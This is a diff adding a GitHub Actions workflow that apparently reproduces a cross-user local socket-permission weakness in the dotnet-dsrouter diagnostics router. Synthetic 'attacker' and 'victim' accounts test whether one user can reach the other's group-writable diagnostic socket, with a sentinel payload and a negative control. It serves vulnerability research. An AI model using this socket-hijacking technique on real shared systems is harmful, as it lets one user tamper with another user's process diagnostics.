@@ -1,0 +1,137 @@
+name: v5-h069-r2
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-h069-r2.yml'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: |
+            10.0.405
+            11.0.101
+      - name: Synthetic two-user local IPC probe
+        shell: bash
+        run: |
+          set -euxo pipefail
+          DOTNET_BIN="$(command -v dotnet)"
+          echo "dotnet=$DOTNET_BIN root=${DOTNET_ROOT:-unset}"
+
+          # isolated synthetic users sharing one group
+          sudo groupadd -f v5h069g
+          id v5h069a >/dev/null 2>&1 || sudo useradd -m -g v5h069g v5h069a
+          id v5h069b >/dev/null 2>&1 || sudo useradd -m -g v5h069g v5h069b
+
+          # install the public diagnostics router tool into a shared dir
+          sudo mkdir -p /opt/v5h069/tools
+          sudo dotnet tool install --tool-path /opt/v5h069/tools dotnet-dsrouter --version 10.0.750501
+          sudo chmod -R a+rX /opt/v5h069
+
+          # fake runtime endpoint: plain TCP listener owned by uid b
+          sudo -u v5h069b env PATH="$PATH" python3 - <<'PY' &
+          import socket
+          s = socket.socket()
+          s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+          s.bind(("127.0.0.1", 9000))
+          s.listen(4)
+          open("/tmp/v5h069-tcp-ready", "w").write("ready")
+          c, _ = s.accept()
+          data = c.recv(4096)
+          open("/tmp/v5h069-tcp-received", "wb").write(data)
+          c.close()
+          s.close()
+          PY
+
+          for i in $(seq 1 30); do
+            [ -f /tmp/v5h069-tcp-ready ] && break
+            sleep 0.2
+          done
+
+          # victim uid a starts the router with a group-writable umask: 002
+          sudo -u v5h069a env PATH="$PATH" DOTNET_ROOT="${DOTNET_ROOT:-}" TMPDIR=/tmp HOME=/home/v5h069a \
+            bash -c 'umask 002; nohup /opt/v5h069/tools/dotnet-dsrouter server-client --tcp-client 127.0.0.1:9000 >/tmp/v5h069-a.log 2>&1 & echo $! > /tmp/v5h069-a.pid'
+
+          SOCK=""
+          for i in $(seq 1 50); do
+            SOCK="$(find /tmp -maxdepth 1 -user v5h069a -name 'dotnet-diagnostic-dsrouter-*' -print -quit 2>/dev/null || true)"
+            [ -n "$SOCK" ] && break
+            sleep 0.2
+          done
+          echo "SOCK_A=$SOCK"
+          [ -n "$SOCK" ]
+          stat -c 'MODE_A=%a OWNER_A=%U GROUP_A=%G' "$SOCK"
+
+          # attacker uid b connects to uid a's socket and sends a sentinel
+          sudo -u v5h069b env PATH="$PATH" python3 - "$SOCK" <<'PY'
+          import socket, sys, time
+          s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+          try:
+              s.connect(sys.argv[1])
+              print("CONNECT_B_OK")
+              s.sendall(b"V5H069-SENTINEL-0123456789\n")
+              time.sleep(1)
+              s.close()
+          except Exception as e:
+              print("CONNECT_B_FAIL", type(e).__name__, e)
+          PY
+
+          for i in $(seq 1 50); do
+            [ -f /tmp/v5h069-tcp-received ] && break
+            sleep 0.2
+          done
+          echo "TCP_RECEIVED=$(cat /tmp/v5h069-tcp-received 2>/dev/null || echo MISSING)"
+
+          # negative control: same victim tool, umask 022, explicit /tmp socket
+          sudo -u v5h069a env PATH="$PATH" DOTNET_ROOT="${DOTNET_ROOT:-}" TMPDIR=/tmp HOME=/home/v5h069a \
+            bash -c 'umask 022; nohup /opt/v5h069/tools/dotnet-dsrouter server-client --ipc-server /tmp/v5h069-neg.sock --tcp-client 127.0.0.1:9000 >/tmp/v5h069-neg.log 2>&1 & echo $! > /tmp/v5h069-neg.pid'
+
+          NEG=/tmp/v5h069-neg.sock
+          for i in $(seq 1 50); do
+            [ -S "$NEG" ] && break
+            sleep 0.2
+          done
+          stat -c 'MODE_NEG=%a OWNER_NEG=%U GROUP_NEG=%G' "$NEG"
+
+          sudo -u v5h069a env PATH="$PATH" python3 - "$NEG" <<'PY'
+          import socket, sys
+          s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+          try:
+              s.connect(sys.argv[1])
+              print("CONNECT_A_SELF_OK")
+              s.close()
+          except Exception as e:
+              print("CONNECT_A_SELF_FAIL", type(e).__name__, e)
+          PY
+
+          sudo -u v5h069b env PATH="$PATH" python3 - "$NEG" <<'PY'
+          import socket, sys
+          s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+          try:
+              s.connect(sys.argv[1])
+              print("CONNECT_B_NEG_OK")
+              s.close()
+          except Exception as e:
+              print("CONNECT_B_NEG_FAIL", type(e).__name__, e)
+          PY
+
+          echo "--- router log (a) ---"; cat /tmp/v5h069-a.log 2>/dev/null || true
+          echo "--- router log (neg) ---"; cat /tmp/v5h069-neg.log 2>/dev/null || true
+          sudo kill "$(cat /tmp/v5h069-a.pid)" 2>/dev/null || true
+          sudo kill "$(cat /tmp/v5h069-neg.pid)" 2>/dev/null || true
+      - name: Cleanup
+        if: always()
+        shell: bash
+        run: |
+          sudo pkill -f dotnet-dsrouter || true
+          sudo pkill -f "v5h069" || true
